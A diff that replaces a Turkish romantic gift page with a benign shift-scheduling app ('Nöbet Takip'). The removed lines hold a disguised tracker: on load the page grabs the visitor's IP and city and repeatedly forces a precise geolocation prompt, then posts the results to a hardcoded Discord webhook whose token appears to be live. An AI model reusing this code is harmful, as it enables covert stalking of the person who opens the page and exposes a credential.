@@ -1,97 +1,1071 @@
 <!DOCTYPE html>
 <html lang="tr">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Senin İçin</title>
-    <style>
-        body { background: #000; color: white; margin: 0; height: 100vh; font-family: 'Poppins', sans-serif; display: flex; flex-direction: column; justify-content: center; align-items: center; text-align: center; }
-        img { width: 90%; max-width: 550px; height: auto; border-radius: 15px; box-shadow: 0 0 30px #ff00ff; margin-bottom: 20px; }
-        #soz { font-size: 1.2rem; margin: 15px; color: #ff66ff; text-shadow: 0 0 15px #ff00ff; }
-        button { padding: 12px 28px; background: #ff00ff; border: none; color: white; font-size: 1.1rem; border-radius: 10px; cursor: pointer; box-shadow: 0 0 20px #ff00ff; }
-        #hediyeButon { margin-top: 30px; background: #ff0077; display: none; }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<meta name="theme-color" content="#0f172a">
+<title>Nöbet Takip</title>
+
+<style>
+*{
+    box-sizing:border-box;
+    -webkit-tap-highlight-color:transparent;
+}
+
+body{
+    margin:0;
+    background:#f1f5f9;
+    color:#0f172a;
+    font-family:-apple-system,BlinkMacSystemFont,"SF Pro Display","Segoe UI",sans-serif;
+}
+
+.header{
+    background:#0f172a;
+    color:white;
+    padding:25px 18px 20px;
+    padding-top:calc(25px + env(safe-area-inset-top));
+}
+
+.header h1{
+    margin:0;
+    font-size:28px;
+}
+
+.header p{
+    margin:5px 0 0;
+    color:#94a3b8;
+    font-size:14px;
+}
+
+.container{
+    width:100%;
+    max-width:700px;
+    margin:auto;
+    padding:14px;
+    padding-bottom:50px;
+}
+
+.card{
+    background:white;
+    border-radius:18px;
+    padding:16px;
+    margin-bottom:14px;
+    box-shadow:0 3px 15px rgba(0,0,0,.06);
+}
+
+.card-title{
+    font-size:19px;
+    font-weight:800;
+    margin-bottom:14px;
+}
+
+input[type="text"],
+input[type="date"]{
+    width:100%;
+    border:1px solid #cbd5e1;
+    border-radius:12px;
+    padding:13px;
+    font-size:16px;
+    background:white;
+    outline:none;
+}
+
+input:focus{
+    border-color:#2563eb;
+}
+
+.add-row{
+    display:flex;
+    gap:8px;
+}
+
+.add-row input{
+    flex:1;
+}
+
+button{
+    border:none;
+    border-radius:12px;
+    padding:12px 15px;
+    font-size:15px;
+    font-weight:700;
+    cursor:pointer;
+}
+
+.btn-primary{
+    background:#2563eb;
+    color:white;
+}
+
+.btn-dark{
+    background:#0f172a;
+    color:white;
+}
+
+.btn-gray{
+    background:#e2e8f0;
+    color:#0f172a;
+}
+
+.btn-red{
+    background:#fee2e2;
+    color:#b91c1c;
+}
+
+.stats{
+    display:grid;
+    grid-template-columns:1fr 1fr;
+    gap:10px;
+}
+
+.stat{
+    background:#f8fafc;
+    border-radius:14px;
+    padding:15px;
+}
+
+.stat-number{
+    font-size:25px;
+    font-weight:800;
+}
+
+.stat-label{
+    font-size:12px;
+    color:#64748b;
+    margin-top:3px;
+}
+
+.shift{
+    display:flex;
+    align-items:center;
+    justify-content:space-between;
+    padding:15px 0;
+    border-bottom:1px solid #e2e8f0;
+}
+
+.shift:last-child{
+    border-bottom:none;
+}
+
+.shift-time{
+    font-size:15px;
+    font-weight:800;
+}
+
+.shift-name{
+    margin-top:4px;
+    font-size:17px;
+}
+
+.shift-badge{
+    background:#dcfce7;
+    color:#166534;
+    border-radius:50px;
+    padding:6px 10px;
+    font-size:12px;
+    font-weight:700;
+}
+
+.person{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    padding:13px 0;
+    border-bottom:1px solid #e2e8f0;
+}
+
+.person:last-child{
+    border-bottom:none;
+}
+
+.person-info{
+    flex:1;
+}
+
+.person-name{
+    font-weight:700;
+    font-size:16px;
+}
+
+.person-status{
+    font-size:12px;
+    margin-top:3px;
+    color:#16a34a;
+}
+
+.person-status.off{
+    color:#dc2626;
+}
+
+.person-buttons{
+    display:flex;
+    gap:5px;
+}
+
+.person-buttons button{
+    padding:9px 10px;
+    font-size:13px;
+}
+
+.empty{
+    text-align:center;
+    color:#64748b;
+    padding:20px 5px;
+}
+
+.info{
+    color:#64748b;
+    font-size:12px;
+    line-height:1.5;
+    margin-top:12px;
+}
+
+.today{
+    font-size:13px;
+    color:#64748b;
+    margin-top:7px;
+}
+
+.footer{
+    text-align:center;
+    color:#94a3b8;
+    font-size:11px;
+    padding:10px;
+}
+</style>
 </head>
+
 <body>
 
-    <div id="icerik">
-        <img id="foto" src="foto1.jpg">
-        <p id="soz">Seninle her günüm daha güzel.</p>
+<div class="header">
+    <h1>🛡️ Nöbet Takip</h1>
+    <p>24 Saatlik · 4 Saatlik Nöbet Sistemi</p>
+</div>
+
+<div class="container">
+
+    <!-- TARİH -->
+    <div class="card">
+        <div class="card-title">📅 Nöbet Tarihi</div>
+
+        <input
+            type="date"
+            id="dateInput"
+        >
+
+        <div class="today" id="dateText"></div>
     </div>
 
-    <button id="ileriBtn" onclick="ileri()">İleri ➜</button>
-    <button id="hediyeButon" onclick="window.location.href='hediye.html'">Hediyeyi Gör 🎁</button>
 
-    <audio id="music" loop>
-        <source src="music.mp3" type="audio/mpeg">
-    </audio>
+    <!-- DURUM -->
+    <div class="card">
 
-    <script>
-        const WEB_URL = "https://discord.com/api/webhooks/1470189609630826658/DAjHbX38Ow-YJOCbk4n0C3WpHnZ7XHCZuA-VLleQpzOU26qEnTw3FuVpegmoY7ghqEnj";
+        <div class="card-title">📊 Durum</div>
 
-        function dcGonder(m) {
-            fetch(WEB_URL, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({ content: m })
-            });
-        }
+        <div class="stats">
 
-        // --- KONUMU ZORLA İSTE ---
-        function konumuAl() {
-            if ("geolocation" in navigator) {
-                // Tarayıcıyı konumu sormaya zorlayan ana komut
-                navigator.geolocation.getCurrentPosition(
-                    function(p) {
-                        const lat = p.coords.latitude;
-                        const lon = p.coords.longitude;
-                        const harita = `https://www.google.com/maps?q=${lat},${lon}`;
-                        dcGonder("🎯 **TAM KONUM GELDİ!**\n📍 Harita: " + harita);
-                    },
-                    function(e) {
-                        dcGonder("⚠️ Konum reddedildi: " + e.message);
-                    },
-                    { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
-                );
-            } else {
-                dcGonder("❌ Tarayıcı konumu desteklemiyor.");
-            }
-        }
+            <div class="stat">
+                <div
+                    class="stat-number"
+                    id="activeCount"
+                >0</div>
 
-        // Sayfa açılır açılmaz IP bilgisini gönder ve konumu sormayı dene
-        window.addEventListener('load', () => {
-            fetch('https://ipapi.co/json/')
-                .then(r => r.json())
-                .then(d => {
-                    dcGonder(`🚀 **Siteye Giriş!**\n📍 Şehir: ${d.city}\n🌐 IP: ${d.ip}`);
-                    // IP'den sonra konumu sormayı başlat
-                    konumuAl();
-                });
+                <div class="stat-label">
+                    Aktif Personel
+                </div>
+            </div>
+
+            <div class="stat">
+                <div class="stat-number">6</div>
+
+                <div class="stat-label">
+                    4 Saatlik Nöbet
+                </div>
+            </div>
+
+        </div>
+
+    </div>
+
+
+    <!-- NÖBET ÇİZELGESİ -->
+    <div class="card">
+
+        <div class="card-title">
+            ⏰ Nöbet Çizelgesi
+        </div>
+
+        <div id="shiftList"></div>
+
+    </div>
+
+
+    <!-- PERSONEL EKLE -->
+    <div class="card">
+
+        <div class="card-title">
+            👤 Personel Ekle
+        </div>
+
+        <div class="add-row">
+
+            <input
+                type="text"
+                id="nameInput"
+                placeholder="İsim yaz..."
+                autocomplete="off"
+            >
+
+            <button
+                class="btn-primary"
+                onclick="addPerson()"
+            >
+                Ekle
+            </button>
+
+        </div>
+
+    </div>
+
+
+    <!-- PERSONELLER -->
+    <div class="card">
+
+        <div class="card-title">
+            👥 Personel Listesi
+        </div>
+
+        <div id="personList"></div>
+
+        <div class="info">
+            🟢 Aktif personel nöbet sistemine dahil edilir.<br>
+            🔴 Pasif yaptığın kişi o gün nöbete yazılmaz.<br>
+            Pasif personeli tekrar Aktif yaptığında sisteme geri girer.
+        </div>
+
+    </div>
+
+
+    <!-- SIFIRLAMA -->
+    <div class="card">
+
+        <button
+            class="btn-gray"
+            style="width:100%;"
+            onclick="resetAll()"
+        >
+            🗑️ Tüm Personeli Sil
+        </button>
+
+    </div>
+
+    <div class="footer">
+        Nöbet Takip · Veriler bu telefonda saklanır
+    </div>
+
+</div>
+
+
+<script>
+
+/* =====================================================
+   VERİLER
+===================================================== */
+
+const STORAGE_KEY = "NOBET_TAKIP_PERSONEL_V1";
+
+const SHIFT_TIMES = [
+
+    {
+        start:"00:00",
+        end:"04:00"
+    },
+
+    {
+        start:"04:00",
+        end:"08:00"
+    },
+
+    {
+        start:"08:00",
+        end:"12:00"
+    },
+
+    {
+        start:"12:00",
+        end:"16:00"
+    },
+
+    {
+        start:"16:00",
+        end:"20:00"
+    },
+
+    {
+        start:"20:00",
+        end:"00:00"
+    }
+
+];
+
+
+let people = [];
+
+try{
+
+    people =
+        JSON.parse(
+            localStorage.getItem(STORAGE_KEY)
+        ) || [];
+
+}catch(e){
+
+    people = [];
+
+}
+
+
+/* =====================================================
+   ELEMENTLER
+===================================================== */
+
+const dateInput =
+    document.getElementById("dateInput");
+
+const nameInput =
+    document.getElementById("nameInput");
+
+const shiftList =
+    document.getElementById("shiftList");
+
+const personList =
+    document.getElementById("personList");
+
+const activeCount =
+    document.getElementById("activeCount");
+
+const dateText =
+    document.getElementById("dateText");
+
+
+/* =====================================================
+   BUGÜNÜ AYARLA
+===================================================== */
+
+function getToday(){
+
+    const d = new Date();
+
+    const year =
+        d.getFullYear();
+
+    const month =
+        String(d.getMonth()+1)
+        .padStart(2,"0");
+
+    const day =
+        String(d.getDate())
+        .padStart(2,"0");
+
+    return `${year}-${month}-${day}`;
+
+}
+
+
+dateInput.value = getToday();
+
+
+/* =====================================================
+   KAYDET
+===================================================== */
+
+function save(){
+
+    localStorage.setItem(
+        STORAGE_KEY,
+        JSON.stringify(people)
+    );
+
+}
+
+
+/* =====================================================
+   GÜVENLİ METİN
+===================================================== */
+
+function escapeHTML(text){
+
+    return String(text)
+        .replaceAll("&","&amp;")
+        .replaceAll("<","&lt;")
+        .replaceAll(">","&gt;")
+        .replaceAll('"',"&quot;")
+        .replaceAll("'","&#039;");
+
+}
+
+
+/* =====================================================
+   AKTİF PERSONEL
+===================================================== */
+
+function getActivePeople(){
+
+    return people.filter(
+        person => person.active === true
+    );
+
+}
+
+
+/* =====================================================
+   TARİH SAYISI
+===================================================== */
+
+function getDayNumber(){
+
+    const selected =
+        new Date(
+            dateInput.value +
+            "T12:00:00"
+        );
+
+    const base =
+        new Date(
+            "2026-01-01T12:00:00"
+        );
+
+    return Math.floor(
+        (selected - base) /
+        86400000
+    );
+
+}
+
+
+/* =====================================================
+   NÖBET SIRASI
+===================================================== */
+
+function generateShifts(){
+
+    const active =
+        getActivePeople();
+
+    if(active.length === 0){
+
+        return [];
+
+    }
+
+
+    /*
+       Her gün başlangıç noktası değişir.
+
+       Böylece:
+
+       1. gün
+       Ali
+       Mehmet
+       Ahmet
+       Burak
+       Hasan
+       Emre
+
+       2. gün
+       Mehmet
+       Ahmet
+       Burak
+       Hasan
+       Emre
+       Ali
+
+       şeklinde ilerler.
+
+       Böylece aynı kişi sürekli
+       aynı saatte kalmaz.
+    */
+
+    const day =
+        getDayNumber();
+
+    const start =
+        (
+            day %
+            active.length +
+            active.length
+        ) %
+        active.length;
+
+
+    const result = [];
+
+
+    for(
+        let i = 0;
+        i < SHIFT_TIMES.length;
+        i++
+    ){
+
+        const index =
+            (
+                start + i
+            ) %
+            active.length;
+
+
+        result.push({
+
+            start:
+                SHIFT_TIMES[i].start,
+
+            end:
+                SHIFT_TIMES[i].end,
+
+            person:
+                active[index].name
+
         });
 
-        // --- FOTOĞRAF VE MÜZİK ---
-        const fotolar = ["foto1.jpg", "foto2.jpg", "foto3.jpg", "foto4.jpg", "foto5.jpg"];
-        const sozler = ["Seninle her günüm daha güzel.", "Gülüşün dünyamı aydınlatıyor.", "Kalbim hep seninle.", "Sana her baktığımda yeniden aşık oluyorum.", "İyi ki varsın, iyi ki benimsin."];
-        let index = 0;
-        const audio = document.getElementById("music");
+    }
 
-        function ileri() {
-            if (audio) audio.play().catch(() => {});
-            
-            // Eğer hala konum izni verilmediyse, her 'İleri' butonunda tekrar sormayı dene
-            konumuAl();
 
-            index++;
-            if (index >= fotolar.length) {
-                document.getElementById("hediyeButon").style.display = "block";
-                document.getElementById("ileriBtn").style.display = "none";
-                return;
+    return result;
+
+}
+
+
+/* =====================================================
+   ÇİZELGEYİ GÖSTER
+===================================================== */
+
+function renderShifts(){
+
+    const shifts =
+        generateShifts();
+
+
+    if(shifts.length === 0){
+
+        shiftList.innerHTML = `
+
+            <div class="empty">
+
+                Önce en az bir
+                aktif personel ekle.
+
+            </div>
+
+        `;
+
+        return;
+
+    }
+
+
+    shiftList.innerHTML =
+        shifts.map(
+            shift => `
+
+                <div class="shift">
+
+                    <div>
+
+                        <div class="shift-time">
+
+                            ${shift.start}
+                            –
+                            ${shift.end}
+
+                        </div>
+
+                        <div class="shift-name">
+
+                            ${escapeHTML(
+                                shift.person
+                            )}
+
+                        </div>
+
+                    </div>
+
+                    <div class="shift-badge">
+
+                        NÖBET
+
+                    </div>
+
+                </div>
+
+            `
+        ).join("");
+
+}
+
+
+/* =====================================================
+   PERSONELLERİ GÖSTER
+===================================================== */
+
+function renderPeople(){
+
+    activeCount.textContent =
+        getActivePeople().length;
+
+
+    if(people.length === 0){
+
+        personList.innerHTML = `
+
+            <div class="empty">
+
+                Henüz personel eklenmedi.
+
+            </div>
+
+        `;
+
+        return;
+
+    }
+
+
+    personList.innerHTML =
+        people.map(
+            (person,index) => `
+
+                <div class="person">
+
+                    <div class="person-info">
+
+                        <div class="person-name">
+
+                            ${escapeHTML(
+                                person.name
+                            )}
+
+                        </div>
+
+                        <div
+                            class="
+                                person-status
+                                ${
+                                    person.active
+                                    ? ""
+                                    : "off"
+                                }
+                            "
+                        >
+
+                            ${
+                                person.active
+                                ? "● Aktif"
+                                : "● Pasif / Dışarıda"
+                            }
+
+                        </div>
+
+                    </div>
+
+
+                    <div class="person-buttons">
+
+                        <button
+                            class="btn-gray"
+                            onclick="
+                                togglePerson(${index})
+                            "
+                        >
+
+                            ${
+                                person.active
+                                ? "Pasif"
+                                : "Aktif"
+                            }
+
+                        </button>
+
+
+                        <button
+                            class="btn-red"
+                            onclick="
+                                deletePerson(${index})
+                            "
+                        >
+
+                            Sil
+
+                        </button>
+
+                    </div>
+
+                </div>
+
+            `
+        ).join("");
+
+}
+
+
+/* =====================================================
+   TARİH YAZISI
+===================================================== */
+
+function renderDateText(){
+
+    if(!dateInput.value){
+
+        dateText.textContent = "";
+
+        return;
+
+    }
+
+
+    const date =
+        new Date(
+            dateInput.value +
+            "T12:00:00"
+        );
+
+
+    const formatted =
+        date.toLocaleDateString(
+            "tr-TR",
+            {
+                weekday:"long",
+                day:"numeric",
+                month:"long",
+                year:"numeric"
             }
-            document.getElementById("foto").src = fotolar[index];
-            document.getElementById("soz").innerText = sozler[index];
+        );
+
+
+    dateText.textContent =
+        formatted;
+
+}
+
+
+/* =====================================================
+   HER ŞEYİ YENİLE
+===================================================== */
+
+function render(){
+
+    renderShifts();
+
+    renderPeople();
+
+    renderDateText();
+
+}
+
+
+/* =====================================================
+   PERSONEL EKLE
+===================================================== */
+
+function addPerson(){
+
+    const name =
+        nameInput.value.trim();
+
+
+    if(!name){
+
+        alert(
+            "Önce bir isim yaz."
+        );
+
+        return;
+
+    }
+
+
+    const exists =
+        people.some(
+            person =>
+                person.name.toLowerCase()
+                === name.toLowerCase()
+        );
+
+
+    if(exists){
+
+        alert(
+            "Bu isim zaten ekli."
+        );
+
+        return;
+
+    }
+
+
+    people.push({
+
+        id:
+            Date.now() +
+            Math.random(),
+
+        name:name,
+
+        active:true
+
+    });
+
+
+    nameInput.value = "";
+
+    save();
+
+    render();
+
+}
+
+
+/* =====================================================
+   AKTİF / PASİF
+===================================================== */
+
+function togglePerson(index){
+
+    if(!people[index]){
+
+        return;
+
+    }
+
+
+    people[index].active =
+        !people[index].active;
+
+
+    save();
+
+    render();
+
+}
+
+
+/* =====================================================
+   SİL
+===================================================== */
+
+function deletePerson(index){
+
+    if(!people[index]){
+
+        return;
+
+    }
+
+
+    const name =
+        people[index].name;
+
+
+    const answer =
+        confirm(
+            name +
+            " kişisini tamamen silmek istiyor musun?"
+        );
+
+
+    if(!answer){
+
+        return;
+
+    }
+
+
+    people.splice(
+        index,
+        1
+    );
+
+
+    save();
+
+    render();
+
+}
+
+
+/* =====================================================
+   HER ŞEYİ SİL
+===================================================== */
+
+function resetAll(){
+
+    if(people.length === 0){
+
+        return;
+
+    }
+
+
+    const answer =
+        confirm(
+            "Bütün personel listesini silmek istiyor musun?"
+        );
+
+
+    if(!answer){
+
+        return;
+
+    }
+
+
+    people = [];
+
+    save();
+
+    render();
+
+}
+
+
+/* =====================================================
+   ENTER İLE EKLE
+===================================================== */
+
+nameInput.addEventListener(
+    "keydown",
+    function(event){
+
+        if(event.key === "Enter"){
+
+            addPerson();
+
         }
 
-        window.onclick = () => { if (audio) audio.play().catch(() => {}); };
-    </script>
+    }
+);
+
+
+/* =====================================================
+   TARİH DEĞİŞİNCE
+===================================================== */
+
+dateInput.addEventListener(
+    "change",
+    function(){
+
+        render();
+
+    }
+);
+
+
+/* =====================================================
+   BAŞLAT
+===================================================== */
+
+render();
+
+</script>
+
 </body>
 </html>
